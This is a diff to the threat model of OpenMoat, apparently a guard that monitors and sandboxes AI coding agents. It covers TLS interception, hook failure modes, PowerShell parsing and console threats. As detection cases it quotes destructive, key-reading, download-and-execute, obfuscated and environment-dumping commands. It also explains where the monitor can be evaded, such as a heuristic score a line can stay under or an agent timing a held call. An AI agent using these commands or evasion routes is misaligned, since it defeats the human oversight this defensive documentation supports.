-- **TLS termination (ADR-043) puts the value into HTTPS, inside `openmoat run` only.**
+- **TLS termination (ADR-043) puts the value into HTTPS, inside `openmoat run`, and
+  for Claude Code sessions under `sandbox.proxy_tls_sessions` (ADR-141 §4).**
   For a secret that says `tls: terminate`, the run's proxy decrypts the agent's tunnel to
   the host with a leaf its own CA signs, checks each request and adds the value outside
-  the sandbox. What it defends against:
+  the sandbox. With `sandbox.proxy_tls_sessions: true` in the person's own policy, the
+  standalone `openmoat proxy` does the same for a Claude Code session whose
+  `SessionStart` hook gave it the CA's certificate (a credential with the trust mark,
+  signed, so a session cannot add it); every other session's tunnel is relayed with the
+  placeholder. A repository policy or pack that sets it does not load. What it widens: the
+  session's TLS clients trust OpenMoat's CA for the hosts its name constraints permit;
+  the key stays in `~/.moat/proxy-ca/`, which `kernel-self` denies. What it defends
+  against:
   - *The agent reading the value back.* The answer is searched for every brokered value
     and stopped before one, raw and without its chunked framing; `Accept-Encoding` is
     forced to `identity` and an answer with any other content coding is refused.
@@ -893,6 +948,47 @@ something OpenMoat claims to stop.
     in the run can only change what it itself trusts;
   - while the run lasts, plaintext of terminated requests and answers in the proxy's
     memory (outside the sandbox).
+- **The standalone proxy's TLS interception is attack surface (ADR-043, ADR-062,
+  ADR-141 §4, ADR-150).** With a proxy CA, `openmoat proxy` decrypts the tunnels of
+  Claude Code sessions to `requests:` hosts, and with `sandbox.proxy_tls_sessions` to
+  the hosts of `tls: terminate` secrets. Three parts can be attacked, each with its
+  limit:
+  - *The CA's key.* Whoever holds it can sign a certificate that every session given
+    the trust files accepts for the CA's hosts. It is made by `openmoat proxy ca init`
+    alone (person-only), written owner-only (0600) in `~/.moat/proxy-ca/`, refused when
+    others may read it or replace its folder, and pinned in the policy lock. No sandbox
+    OpenMoat writes lets a command read it: tests check Seatbelt's profile, Claude Code's
+    `denyRead`, Landlock's grants and the Isolated tier's mounts (the `proxy_keys` tests
+    in `crates/openmoat-cli/src/sandbox/`), and `kernel-self` denies it to the agent's
+    own tools. A session gets the certificate, never the key. The CA's name constraints
+    limit it to the hosts it was made for, with no IP address, so a stolen key signs
+    for nothing else. Leaf certificates are made in memory per host, never written, and
+    valid for three days at most. Rotation is `openmoat proxy ca init` again, then a
+    restart of the proxy ([USAGE.md](USAGE.md)); a session started before it trusts the
+    old certificate, whose key is gone, until it starts again. Limits: a process of the
+    person's own account outside every sandbox can read the key, as it can every file
+    of that account; and the CA lasts a year unless rotated.
+  - *TLS and HTTP parsing.* The agent's side of a decrypted tunnel and the host's
+    answer are parsed by the proxy, outside the sandbox. TLS is rustls (HTTP/1.1 only,
+    HTTP/2 refused in the handshake); HTTP is `httparse` and the proxy's own body and
+    answer readers. The `proxy_parse` fuzz target covers the request head and the
+    `ClientHello` before a tunnel; `tunnel_exchange` covers the exchange inside one: the
+    head and its `Host` against the CONNECT host, the leak check, the request and
+    `allow` rules, chunked and sized bodies, one request per tunnel, and the answer's
+    search for brokered values, and asserts that no second request, no other host's
+    secret and no brokered value in an answer gets through. Limits: rustls's own
+    parsing is not fuzzed here (rustls fuzzes it upstream), and a parser bug the fuzzers
+    have not found runs with the proxy's rights: the secrets' values and the CA's key
+    are in its memory.
+  - *Credential inheritance.* Which session a tunnel belongs to, and whether it may be
+    decrypted, comes from the session's proxy credential, which every process of the
+    session inherits (the item "A proxy credential is shared by everything in its
+    session" above). The trust mark is signed, so a session issued without the trust
+    files is never decrypted and cannot claim to be one
+    (`crates/openmoat-cli/src/proxy_session/tests.rs`,
+    `crates/openmoat-proxy/src/session/tests.rs`). Limits: a process that holds a
+    session's credential sends as that session, under its taint and rules, until the
+    credential expires or the session ends.
 - **By default the host sandboxes' own proxies decide network.** The default is no
   `sandbox.proxy_port`. Claude Code's and Codex's proxies then enforce the policy's
   domain names, with no direct route out. They do not write OpenMoat's audit log and
@@ -983,6 +1079,24 @@ something OpenMoat claims to stop.
   | Ours: no decision by the guard's deadline (30 s, `GUARD_BUDGET_S`, or the host's shortest limit less 5 s: 25 s for Hermes Agent; ADR-120) | deny in the payload's event's format, exit 2, written once by a watchdog thread whatever the decision is stuck on; listed in `~/.moat/guard-hangs.log`, and in the audit log as `hook-deadline` where it can still be written | same | same | same | same | same, at 25 s | same | same | deny on stdout, exit 0 | same | same | same |
   | Ours: the guard cannot answer at all before the host's limit (stopped, or killed with the hook command) | the host's "Hook times out" row | same | same | same | same | same | same | same | same | same | same | same |
   | Ours: hook missing, out of date or naming a binary that does not exist | `openmoat status` and `openmoat doctor`: `not protected` | same | same, and an entry without `failClosed: true` | same (the plugin file and its `openclaw.json` entries); a plugin that has not reported loading since it was written or OpenClaw changed is a note (ADR-042) | same | same, and a hook its `shell-hooks-allowlist.json` does not approve or an entry without `fail_closed: true` | same (the script, which OpenMoat owns whole) | same, and an entry without `on_failure: block` (stale) | same, and an entry with `enabled` not `true` | not applicable: `cn` fires no hooks (below) | same, and `disableAllHooks` in its settings | same |
+
+  With OpenMoat's hook entry as `openmoat init` writes it (the fail-closed flags above,
+  and the hook command's own exit 2 where the guard could not run, ADR-109), each agent
+  has one state, derived from its `HostSpec::hook_failure` (`HookFailure::state`):
+  **fails closed**; **fails open**: the Cline CLI (its hook script cannot start on native
+  Windows, and Cline has no setting that blocks a failed hook) and the Continue CLI (it
+  runs no hooks); or **fails closed from a version**: Claude Code from 2.1.295, with
+  `onFailure: "block"` on OpenMoat's entry, and open before. The generated table in
+  [LIMITS.md](LIMITS.md#if-the-hook-fails) lists every agent's state. A hook that fails
+  open is a gap only when the hook fails, but nothing then checks the call. Two ways close
+  it: an agent version that blocks (update it, then run `openmoat init`, which writes the
+  flag), or `openmoat run`, whose OS sandbox holds whether or not the hook answers. With
+  `sandbox.strict: true` in the person's policy, `openmoat guard` denies every call of an
+  agent whose hook fails open with `hook-fails-open`, outside `openmoat run`: for Claude
+  Code, unless every copy found on `PATH` and in an editor extension reports 2.1.295 or
+  later and OpenMoat's entry carries the flag; a version that cannot be read is a refusal
+  (ADR-149). `openmoat doctor` names each such agent with its fix, and `doctor --verbose`
+  lists every agent's state.
 
   What `openmoat status` and `openmoat doctor` print as each host's `known gaps`, and what the
   host does when its hook fails, generated from its `HostSpec` (`gaps`,
@@ -1369,7 +1483,9 @@ something OpenMoat claims to stop.
   `write_bash` and `write_powershell` type keys into a shell (or a program it runs)
   that is already open, which joins them to what came before: the typed text is
   checked on its own and the call needs review (`unchecked`), so a command split over two
-  calls is never passed piece by piece. `powershell` is `unparseable`. Copilot's
+  calls is never passed piece by piece. `powershell` is read by the PowerShell reader
+  (ADR-144): a line it reads in full is decided as its POSIX reading, any other stays
+  `unparseable`. Copilot's
   shells also keep their working directory between calls, while the payload names
   only the session's: a command that leaves its shell in a directory OpenMoat cannot
   know (`cd "$X"`, `cd -`, `popd`, `eval`) needs review (`unchecked`), and a `cd` to a
@@ -1500,26 +1616,43 @@ something OpenMoat claims to stop.
 <!-- generated:hosts-workdir -->
 - **Codex chooses where a call runs.** Codex sends a call's own working directory as `cwd` (a shell call's `workdir`, which the model picks) and starts every hook in the session's directory. When the `cwd` lies outside the session's project, `openmoat guard` decides the call from the session's directory, as the command run after a `cd` to the `cwd`, with every relative path taken from it: a write from `~/Library/LaunchAgents` is checked as that path, and a model-chosen directory never decides which directory is the project. A session started outside any project (the home directory) keeps a `cwd` inside a git work tree as its project.
 <!-- /generated -->
-- **PowerShell is read in preview only.** A PowerShell command is always `unparseable`, which
-  the default policy defers to the agent's own prompt (and a `review` catch-all holds it for review).
-  A minimal reader (ADR-116) adds the atoms of the simple statements it reads, as the POSIX
-  commands that do the same, so a default rule denies or holds them (`Remove-Item -Recurse ~`,
-  `Get-Content` of a key, a download piped into `iex`); a statement with script blocks,
-  parentheses or arrays, here-strings, splatting and cmdlets outside its table add no atom
-  but their literal paths and `$env:` reads. Injected input reads its text for the hosts and
-  paths it names, and a planted one makes it need review (POLICY.md §4.1.2). A PowerShell
-  line given to a POSIX shell tool is lexed as POSIX and usually falls through to the
-  catch-all default.
+- **PowerShell is read only as far as the reader's tables go.** A PowerShell line the reader
+  reads in full is decided as the POSIX line it reads as (ADR-144): statements, pipelines,
+  `&&` and `||`, backtick escapes, `$env:` variables, here-strings, `iex` of one literal
+  string, `-EncodedCommand` (decoded, and still held as `opaque-code`), and the cmdlets and
+  aliases of its table that read, write, remove, copy, list, fetch, send, start processes
+  or only shape output. A line with any part it does not read stays `unparseable`, which
+  the default policy defers to the agent's own prompt (a `review` catch-all holds it), and
+  keeps the atoms of what it read: script blocks, parentheses, arrays and `[type]` syntax;
+  splatting, a member or an index of a variable, `--%`; a cmdlet outside the table, one of
+  PowerShell's own aliases that would read as another POSIX command (`sc`, `r`, `kill`), a
+  Windows program that differs from its POSIX namesake (`expand`, `replace`, `format`); a
+  parameter the table does not list; a provider or UNC path (`Env:PATH`, `HKCU:\…`,
+  `\\host\share`); `Import-Module` by name. A user's PowerShell profile can alias any
+  name, which the reader does not see, and the default policy names no Windows start-up
+  file (`$PROFILE`, the `Startup` folder, the `Run` registry keys). Injected input reads a
+  PowerShell line's text for the hosts and paths it names, and a planted one makes it
+  need review (POLICY.md §4.1.2). A PowerShell line given to a POSIX shell tool is lexed
+  as POSIX and usually falls through to the catch-all default. Agents whose Windows shell
+  may be Git Bash, PowerShell or `cmd` (Antigravity CLI, OpenCode, Crush, goose) send it
+  unnamed, so it stays `unparseable`.
 - **The obfuscation score is a heuristic.** A line whose score after MITRE DET0505's
   signals reaches 3 is held for review (`obfuscated`, ADR-116); a line can be written to
-  stay under it, and the score never loosens a verdict. It is calibrated against the
-  conformance suite's allowed fixtures and MoatBench's steps, none of which reaches it.
+  stay under it, and the score never loosens a verdict. Since ADR-144 a command built at
+  run time (an expansion as the command, `eval`, a shell's `-c` handed a substitution)
+  that also decodes or escapes a printable letter scores 3 on its own (`x=$(… | base64
+  -d); $x`, `sh -c "$(printf '\162\155 …')"`). It is calibrated against the conformance
+  suite's allowed fixtures and MoatBench's steps, none of which reaches it.
 - **Pattern lists are incomplete by nature.** Pseudo-terminal routes to `openmoat allow`
   (ADR-011, ADR-014), environment dumps through interpreters (`python -c
   'print(os.environ)'`, ADR-010), and options that run programs (ADR-012) are matched
   by lists. Spellings outside the lists defer to the agent's own prompt or, if a broad allow covers them, are
   allowed.
-- **Interpreter code is scanned, not parsed.** Inline code that calls a write API
+- **Interpreter code is scanned, not parsed.** The commands inline Python and Node code
+  runs through a literal call (`os.system('…')`, `subprocess.run(['…'])`,
+  `child_process`'s `execSync('…')` and `spawnSync('…', ['…'])`) are classified as the
+  shell lines they are (ADR-144); a call given anything but literals is the scan's, and
+  other interpreters (Ruby, Perl, PHP) are scanned only. Inline code that calls a write API
   (`open(p, "w")`, `write_text`, `fs.writeFileSync`, `File.write`, Perl's `">x"`, …)
   writes every file name it shows as literal text, since the scan cannot tell which one
   the write goes to; a name it builds at run time makes the code opaque (`opaque-code`
@@ -1564,7 +1697,7 @@ something OpenMoat claims to stop.
   `Glob` and `Grep` are checked as reads of their search directory, as before:
   `Glob` returns names, not contents, and `Grep` searches the whole directory
   whatever its `glob` filter.
-- **The terminal check is not a boundary.** `openmoat allow`, `openmoat edit`, `openmoat secret`, `openmoat trust`, `openmoat uninstall`,
+- **The terminal check is not a boundary.** `openmoat allow`, `openmoat policy edit`, `openmoat secret`, `openmoat trust`, `openmoat uninstall`,
   `openmoat sandbox sync`, `openmoat mcp accept`/`wrap`/`unwrap`, `openmoat proxy ca init` and `openmoat doctor --accept` check
   for a TTY, and refuse when an
   agent (`claude`, `codex`, `cursor-agent`, the Continue CLI's `cn`, `copilot`, `gemini`,
@@ -1649,9 +1782,9 @@ something OpenMoat claims to stop.
 - **A policy change is checked for widening, not reviewed for intent** (ADR-111).
   `openmoat policy upgrade`, `openmoat trust`, `openmoat policy install` and the merge
   check (`diff-widens`) list every call a change moves toward allow, proven over every
-  subject for path, host, fetch, environment and MCP rules where the search finishes,
-  checked over generated and bundled cases only for shell commands, request rules and
-  whole calls. A person who accepts a widening (`--accept-widening`, a yes to `trust`)
+  subject for path, host, fetch, environment, MCP, shell and request rules where the
+  search finishes (ADR-143), checked over generated and bundled cases only for whole
+  calls (how a call becomes atoms, and its folder, taint, staging and pin layers). A person who accepts a widening (`--accept-widening`, a yes to `trust`)
   still accepts it; and a change of the classifier (how a command becomes atoms) is
   not a policy change, so the conformance suite remains its check.
 - **The binary is pinned by path, not digest** (ADR-006, ADR-016). Whoever can replace
@@ -1699,7 +1832,18 @@ something OpenMoat claims to stop.
   the same limits (not the OS keychain, since the guard signs from hooks; ADR-110 §2),
   so code running as the user outside any sandbox can sign checkpoints of a rewritten
   log from then on, and can delete those kept in `~/.moat/checkpoints/`. A copy kept off
-  the machine, or handed to a witness, still shows the rewrite. On Windows the key
+  the machine still shows the rewrite. A witness (ADR-142) makes that record without
+  the person copying anything: `openmoat audit checkpoint --witness <url>`, a person's
+  command and never a default, has a C2SP `tlog-witness` witness on another machine
+  cosign the checkpoint after a consistency proof from the one it cosigned last. Once
+  it cosigned `n` events, a rewrite or cut of them by someone holding both keys gets
+  `422` from the witness, and the cosigned checkpoint fails `openmoat audit verify`,
+  which names the witness. Events after its last cosignature are not covered, and the
+  witness keys in `~/.moat/witnesses.json` are only as safe as that account: someone
+  with it can swap in their own witness key and forge a cosignature the local check
+  accepts, so the key to rely on is the one kept off the machine. Only the checkpoint
+  and the proof's hashes are sent, never an event. No public transparency log is used
+  (ADR-142 §6). On Windows the key
   file is guarded by the state directory's access list, not mode bits. Keeping
   the head hash or count elsewhere on the same machine would need a second write on
   every `guard` call and could be rewritten by the same attacker, so it is not done.
@@ -1786,6 +1930,9 @@ something OpenMoat claims to stop.
   answers only the session's own processes, only for the secret's own host (git), and
   records each answer (`proxy-helper`); a value sent to another host is refused where the
   proxy reads the request, not inside a tunnel it does not open to another allowed host.
+  Only a minted value is ever handed to a helper (ADR-141), so a long-lived token cannot
+  reach the session that way; Claude Code sessions `openmoat proxy` serves get the
+  helpers from their start hook, as `openmoat run` sessions do.
   The agent's own login stays readable to its child commands (ADR-054). GitHub OAuth and
   personal access tokens cannot be narrowed, so they are never minted from.
 
@@ -1812,8 +1959,8 @@ something OpenMoat claims to stop.
 - **Fuzzing.** `cargo fuzz` targets for the shell path through the engine, policy
   parsing, host payloads, `openmoat allow --always` patterns, the proxy's request
   parser, OpenClaw's JSON5 config, repository policy merging, the MCP gateway's
-  framing and routing, and `check-diff`'s diff parser, run by hand (CONTRIBUTING
-  "Fuzzing").
+  framing and routing, `check-diff`'s diff parser, and the Cloud protocol's messages
+  (§8), run by hand (CONTRIBUTING "Fuzzing").
 - **Differential suite** (`tests/differential/scenarios.yaml`): each scenario runs
   against the hook decision and each host sandbox whose binary is present, and hostile
   project scripts run under `openmoat run`, Claude Code's sandbox and Codex's `openmoat`
@@ -1830,3 +1977,165 @@ something OpenMoat claims to stop.
   default and run by hand on Linux (`-- --ignored`).
 - **Planned:** the full MoatBench, which measures attack success with and without OpenMoat across live agents ([ROADMAP.md](ROADMAP.md)). Prompt fatigue is measured
   today only by `openmoat report` (reviews per active hour).
+
+## 7. The JavaScript packages (ADR-151)
+
+The pnpm workspace (`packages/*`, `apps/*`, `sdk/js`) builds the interface code: today
+`@openmoat/ui` and `@openmoat/console`. What could go wrong is in how it is built and
+installed, and, for the console, in what it shows and relays; neither decides a call.
+
+| Threat | What stops it | Proved by |
+|---|---|---|
+| A dependency swapped or added in the install (a typo-squat, a changed tarball for the same version, an unreviewed upgrade) | `@openmoat/ui` has no dependencies at all. `@openmoat/console` has none of its own at run time: React, React Router and TanStack Query are peer dependencies the host app provides, and its build and test tools are development dependencies. Every one is pinned to an exact version, published at least two weeks before it was added. `pnpm-lock.yaml` is committed with each package's integrity hash, and CI installs with `--frozen-lockfile`, so a lockfile that disagrees with `package.json` fails the run | The `js` job in `ci.yml` |
+| Code that runs at install time | pnpm 10 runs no dependency's lifecycle scripts unless the workspace allows them by name; this workspace allows none | The `js` job installs with pnpm's default |
+| A CI step taken over through an action tag that moved | Every action in the `js` job is pinned to a full commit SHA, with its version in a comment. The job has read-only repository permissions and checks out without keeping the token (`persist-credentials: false`) | `ci.yml` |
+| Data sent out by the build tool | Turborepo's telemetry is off in CI (`TURBO_TELEMETRY_DISABLED`) | `ci.yml` |
+| A colour or token change that makes text unreadable, or a component naming a token that does not exist | `packages/ui/scripts/check.mjs`: WCAG 4.5:1 contrast for every text colour on its surfaces in both themes, both themes naming the same tokens, no direct colours in components | `pnpm -w check`, run by the `js` job |
+
+Open:
+- `@openmoat/ui` is private and unpublished. When it or the console is published to
+  npm, it is to use the same trusted publishing as the SDK, with provenance, before the
+  first release.
+- No automated update check watches the workspace's dependencies yet.
+
+### Console (`@openmoat/console`)
+
+The console shows what machines decided and relays a person's answer to a held call
+(ADR-151, ADR-152 §7). It runs in two hosts: the local console of `openmoat serve`
+(loopback, a token for the run, read-only; ADR-066) and OpenMoat Cloud. It reads
+everything through one `ConsoleData` interface; the host supplies it, and the HTTP
+headers the page is served with. Its assets: the people looking at it, and the held calls
+it can answer.
+
+| Threat | What stops it | Proved by |
+|---|---|---|
+| Script injection from event data: a command line, a file path, a machine or agent name, a rule id or a held call's reason that holds markup, which an agent or a stolen machine token (ADR-152) can choose | Every value from `ConsoleData` is rendered by React as text. No `dangerouslySetInnerHTML`, `innerHTML`, `eval` or `new Function` anywhere in the package; a lint rule (`eslint.config.js`) fails the check on any of them, and on any inline `style` outside the charts' computed geometry. A held call's diff is split into lines and coloured by class, still as text | `test/escaping.test.tsx`: markup in a command, machine, agent, tool, rule, held text and reason shows as characters and makes no element |
+| A command shown that the machine never sent in full | A call's text is shown only when the data carries it (`CallText.shown === 'text'`, which a machine sends only with full text turned on, ADR-152 §5); otherwise the console shows the keyed hash's first six digits, or "path not sent" for a file | `test/escaping.test.tsx` ("a metadata-only call never shows text") |
+| An answer relayed to a machine that cannot check it, or a Cloud console that appears to answer while the relay (ADR-152 §7) is not built | The relay is PLANNED: the `answerApprovals` capability is off in Cloud by default and always off locally. Even with it on, Approve and Decline show only for a call whose machine says it takes a relayed answer (`Approval.relay`), never for the person's own call (`Approval.own`); every other call shows its machine's own command for exactly that call, `openmoat allow <call-id>`, and "First answer wins". A deny never waits, so it is never listed | `test/approvals.test.tsx` ("the relay is PLANNED"): by default no Approve button and the command instead, in Approvals and the Inbox; with the relay on but a machine that does not take it, still the command; never the person's own call; the local console never answers. `test/daily.test.tsx`: `CLOUD_CAPABILITIES.answerApprovals` is false |
+| The wrong held call approved at the machine: with two calls held, a person reads one in the console or on the phone and runs `openmoat allow --last`, which takes the newest review of any session, possibly the other one (an agent can time a second call to be the newest) | Wherever a held call's request id is known (the Inbox's held-call rows, Approvals' detail and list) the console shows and copies `openmoat allow <call-id>` with that call's code, never `--last`; `--last` stays only where no id is known (`allowCommand`). At the machine, `openmoat allow <call-id>` takes only a request signed with this machine's approval key whose id starts with what was given, refuses an unknown, expired, already answered or used id, and an id more than one request starts with; it finds the call's audit row by the request's session, working directory and rules and the gate's own note naming the request at the start of a reason (an agent's text quoted later in a reason does not match), shows that call and asks before approving, with every check `--last` has (person at a terminal, no agent parent, lock drift, `--always` on session-written code, no session id). `openmoat allow` from an agent stays denied (`kernel-self`) | `remote::tests::held` (one id names one call and no other; unknown, expired, answered and ambiguous ids refused; the row is the review the gate wrote, not another session's or a quoted note); e2e `remote_approvals::allow_with_a_call_id_approves_exactly_that_held_call` (two held calls: the id approves only its own; declined at the prompt approves nothing; an answered id is refused) and `allow_with_an_unknown_call_id_is_refused`; `test/approvals.test.tsx` and `test/review-gaps-2.test.tsx` (`allowCommand`: the call's code, `--last` without an id) |
+| A spoofed or confused approval: an answer for a different call than the one on screen, a stray click, or a page that tricks a person into approving | Where the relay is on: "Approve once" and "Decline" each need a second click on a separate confirm button that states the machine and the time left. The answer is one `answerApproval` call with exactly the request id and call digest the call was drawn with, and nothing else. The console never decides: the machine checks the approver, the rule, the digest, the expiry and single use, and the console shows the machine's refusal ("Nothing ran") as it came | `test/approvals.test.tsx`: the call carries exactly `{ id, digest, answer }`, once, only after confirming; the A key and Cancel send nothing; a refusal is shown word for word |
+| A machine's token revoked by a stray or hijacked click, so its events stop arriving | "Revoke token…" shows only in Cloud mode with `revokeMachines` and the person's `machines.manage`, and opens a dialog that names the machine and what happens; Revoke there is one `revokeMachine` call for exactly that machine. A revoked machine keeps enforcing its own policy; only its reporting stops | `test/machines.test.tsx`: the call carries exactly that machine's id, once, only after confirming; Cancel revokes nothing; neither local mode, the capability off nor a role without `machines.manage` offers it |
+| A page reached by a deep link that the role, the workspace or the mode does not allow, showing or changing what it should not | Every page that is not everywhere sits behind one guard (`ConsoleApp`'s `Guard`, from the nav rows and `PAGES`): in the local console a Cloud page renders "This page is in Cloud only" and asks the data nothing; a team page in a Personal workspace, or a page whose capability is off, does not exist; a page the host hid for the role (`hiddenNav`) shows "You don’t have access", the permission and who to ask, and asks the data nothing. Controls inside a page follow the person's `grants` (MCP decisions, New rule, Publish, Revoke, case notes and Resolve). The host still checks every request | `test/daily.test.tsx` ("gating"): every Cloud page in local mode; a Personal workspace; a capability off; a hidden page by its row id and by a page id; a read-only role on MCP and Policies. `the local data never asks the API for a Cloud page`: `createLocalData` rejects Cloud reads and writes without a request |
+| A team rule that widens what machines allow, added from the console | The new-rule form offers narrow, review and deny only (`EFFECTS`); there is no allow, and no free policy text is sent. A rule goes into the draft as a shadow rule by default, against the draft's version; nothing reaches a machine until the draft is signed, published and accepted on each machine with `openmoat team update` (ADR-155). The library's "Add" and the rollout's actions are the host's (`onAction`), behind `policies.edit` and `policies.publish` | `test/daily.test.tsx` ("a new rule can only make machines stricter"): the effects are exactly narrow, review and deny; shadow is on; the request carries the draft's version; a conflict is shown and Keep mine sends against the version now; local mode cannot add a rule |
+| A safeguard of approvals turned off from the console: self-approval, the signed single-use answer, or relaying a deny | Approval settings show those three as locked, always on; the form sends only who may approve (roles, groups) and the minimum number of approvers, against the settings' version. Which rule ids a machine lets be answered remotely is set on the machine and shown read-only | `test/daily.test.tsx` ("approval settings"): the locked safeguards are disabled; a save carries only the editable fields and the version seen |
+| Protection read as off when the machine did not report it, so a person "fixes" what was fine or trusts what was never checked | A machine's protection rows are `null` when not reported and read "not reported by this machine" (Cloud) or "not recorded on this machine" (local), never "off"; only an "off" row shows its command, and every command is a real one. The local API has no endpoint for these rows, so the local console derives the agents' own sandboxes from the inventory and says the rest is not recorded, with `openmoat status` to see it | `test/daily.test.tsx`: `protectionOf` leaves every unknown row `null`; the local Protection tab shows six "not recorded" rows and no "off"; "every command a page shows is a real one" checks each page's commands against `spec/facts/cli.json` |
+| A local console left open after `openmoat serve` stopped, or opened with a link without its token, read as live | When the local API answers no more or refuses the token, the whole page becomes "This console stopped" with `openmoat serve` to run again, and says the machine keeps protecting; a link without a token shows the same page | `test/daily.test.tsx` ("stopped"): offline and unauthorised both show it, without the shell |
+| Cross-workspace cache leakage: in Cloud, one person with several organisations (or one browser with several tabs) sees one organisation's cached data under another's name, or a change in one reloads or overwrites the other's | Cloud builds one `ConsoleData` per workspace, bound to its organisation's id. The host's `cacheScope` (`['org', orgId]`) prefixes every query key, mutation key and invalidation the console makes, through one key factory (`consoleKeys`, `useConsoleKeys`); a new scope also remounts the screens, so no selection or live list carries over. A test reads the sources and fails on any `useQuery`, `useMutation`, invalidation or cache read that does not take its key from the factory | `test/cache-scope.test.tsx`: two workspaces on one `QueryClient` share no entry and each shows its own data (and without a scope they would share one); revoking a machine in one marks nothing of the other stale; a new scope clears a selection; the source scan, with fixtures that prove it catches a bypass |
+| A link in the shell sends the person off-site or runs script: a host bug, or a workspace name, live line or address that came from another tenant's data, puts `javascript:`, `data:`, another origin or a protocol-relative `//host` into a workspace row, a workspace-menu action, the bell or a New item | The shell builds those links only from host-provided addresses that stay in the page's origin (`sameOriginHref`: a path starting with one `/`, or a full http(s) URL whose origin is the page's; control characters and backslashes refused). A row whose address fails is not drawn. Documentation links come from the brand and must be https (`externalHref`) | `test/shell.test.tsx`: "workspace-menu links are built only from same-origin hrefs: javascript:, data:, another host and //host are dropped" |
+| Script injection through the shell's host data: a workspace's name or live line ("2 waiting for you"), or the person's name or e-mail, carrying markup | Every one is rendered by React as text, like the screens' data; the shell has no inline style and no HTML sink (the same lint rules) | `test/shell.test.tsx`: "live lines, names and e-mails are rendered as text" |
+| The palette shows another workspace's results: a search answered for one organisation shown under another's name on a shared query client | The palette searches through the workspace's own `ConsoleData`, with its key from `consoleKeys` under the workspace's `cacheScope`, so another workspace's cached answer is never read; it lists only what the data returns, so results the role cannot see are left out | `test/shell.test.tsx`: "never shows another workspace’s results: search is filed under the workspace’s cache scope"; the source scan in `test/cache-scope.test.tsx` |
+| Brand injection: a white-label host's brand fields (product name, logo, links, colours) used to put HTML, script, a tracking request or a CSS escape on the page | The product name and link labels are rendered as text. A logo address must be same-origin, or a base64 `data:image/…` URL the host opts in to (`allowDataUrl`); an image is never fetched from another origin. Docs, support, status and legal links must be https. A colour must be `#rgb` or `#rrggbb` and is written only onto the shell's wrapper as one of a fixed list of tokens (`BRAND_TOKENS`) through `style.setProperty`, so no other property or `url()` can be set. A field that fails is dropped, never passed through | `test/shell.test.tsx`: "brand injection: markup in the name is text; unsafe logo, links and colours are dropped" and "a non-default brand: no default name or colour leaks into the shell" |
+| A lost update: two people edit the same finding, and the later edit silently overwrites the earlier, or a retried answer to a held call counts twice | Marking a finding sends the version the row was drawn with (`ifVersion`); a stale one is refused with a `conflict` naming who changed it and when, nothing is saved, and the page offers "Review" or "Keep mine" (sent against the current version, on purpose). An answer to a held call carries one idempotency key per call and answer, reused by a retry, and the service answers a repeat with the first outcome | `test/versions.test.tsx` |
+| A session's taint chain shows what the session read: a secret file's path, a fetched URL or a host, which protocol v1.1 never sends (ADR-153 §3), put on screen by a full-text machine's call text or by a host that fills a rule id with a path | The taint chain is drawn from `TaintLink`s only: each step's kind from a closed list and its rule id, shown only when it fits the protocol's `RuleId` shape (lowercase letters, digits, `-`, `_`, `.`, `:`; no `/`, `~` or space), otherwise as "rule id not shown". The chain never reads the calls' text, even from a machine that sends full text; files written are a count and keyed hashes | `test/daily.test.tsx` ("rule ids and kinds only, even from a full-text machine and a host that put a path where a rule id goes"): a chain with a path and a URL in its rule ids and a path in its kind, beside a full-text call naming both, shows none of them |
+| Usage read as complete when it is not: an agent that reports no tokens shown as 0, so a team concludes it used nothing, or a model name used to carry text | Token counts are `null` when not reported and the console writes "not reported" ("not reported by this machine", or "not recorded on this machine" locally), never 0 (ADR-153 §5); with no machine sharing usage the page says how to turn it on (`share: usage`, then `openmoat doctor --accept`), and the Usage page lists which agents report tokens. A model name is shown only in the protocol's `ModelName` shape | `test/daily.test.tsx` ("usage is opt-in"): a session without usage shows no zero; Codex's row reads "not reported"; no machine sharing usage shows how to turn it on; a model name outside the shape is not shown. `test/sample.test.ts`: no sample count is a zero standing for "not reported" |
+| A team's MCP decision read as the machines' acceptance: "Mark as approved for the team" taken to mean the changed tool now runs on every machine | Cloud only (`markMcpApproved`, never in local mode). It needs a confirming click that says each machine still holds the tool until someone accepts it there; it is one `decideMcpServer` call against the server's version, and its result says no machine accepted it. Every change card, and the page without one, says "Each machine accepts it with `openmoat mcp accept` at its terminal"; locally the page shows that command | `test/daily.test.tsx` ("MCP"): the result says no machine accepted it; local mode shows the accept command and offers no team decision; a role without `mcp.govern` sees no decision |
+| Clickjacking: the console framed by another site, so a click lands on "Approve" | The host serves the page with `Content-Security-Policy: frame-ancestors 'none'` (and `X-Frame-Options: DENY`); the console cannot set headers itself. The two-click confirmation above also means one hijacked click answers nothing | The local console's headers: `openmoat-api`'s `tests::every_response_carries_the_strict_headers_and_no_cookie_or_cors` (Local console, below). **Open** for Cloud: its app's tests must check its own |
+| Stale data: a page left open that shows a held call after it expired or was answered elsewhere | Each query is fresh for 15 seconds and reloads when it is opened again; the approvals page reads the clock every second, marks an expired request "expired" and disables its buttons; the machine refuses an expired or used answer whatever the page shows | `test/approvals.test.tsx` ("an expired request cannot be answered from a stale page"). **Open**: no push from the host yet tells an open page that a request was answered elsewhere; until a host streams those, the page shows it at its next reload |
+
+### Local console (`openmoat serve`, `openmoat-api`)
+
+`openmoat serve` serves the console's page, embedded in the binary, and an API on
+127.0.0.1 that answers it from this machine's audit log, inventory, held calls, policy
+and MCP pins (ADR-066, ADR-157). Its assets: the audit log's contents (what every agent
+ran, read and fetched), and the run's token, which reads them. The tests named here are in
+`crates/openmoat-api/src/tests.rs` (`api::tests`), `src/views/tests.rs` (`views::tests`),
+`crates/openmoat-cli/src/commands/serve/tests.rs` (`serve::tests`),
+`crates/openmoat-cli/tests/e2e/serve.rs` and `human_only.rs` (e2e), and
+`packages/console/test/local-data.test.ts` (JS).
+
+| Threat | What stops it | Proved by |
+|---|---|---|
+| DNS rebinding: a page on `evil.example` makes its name resolve to 127.0.0.1 and reads the answers as its own origin | Every request's `Host` must be `127.0.0.1`, `localhost` or `[::1]` with this port (bare only on port 80); any other, none, or two are refused before anything is read, the console's files included | `api::tests::a_host_header_that_is_not_a_loopback_name_of_this_port_is_refused`, `the_console_files_need_no_token_but_pass_every_other_check`; e2e `serve_answers_the_api_only_with_the_token_and_shows_metadata_only` |
